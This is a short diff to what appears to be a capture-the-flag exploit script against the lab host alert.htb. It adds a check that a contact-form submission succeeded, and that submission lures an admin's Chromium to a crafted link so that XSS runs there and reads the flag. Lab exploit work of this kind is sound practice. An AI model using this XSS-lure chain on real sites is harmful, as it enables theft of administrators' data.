@@ -92,7 +92,8 @@ data = urllib.parse.urlencode({
     "email": "reviewer@example.com",
     "message": "Please review http://alert.htb" + share,
 }).encode()
-send("/contact.php", data, {"Content-Type": "application/x-www-form-urlencoded"})
+_, contact_confirmation = send("/contact.php", data, {"Content-Type": "application/x-www-form-urlencoded"})
+assert "Message received." in contact_confirmation, "Contact form hid successful submission feedback"
 
 print("[5/7] Wait for target-local Chromium to execute XSS and read the real Flag")
 assert arrived.wait(75), "Admin Chromium did not return the expected Flag"
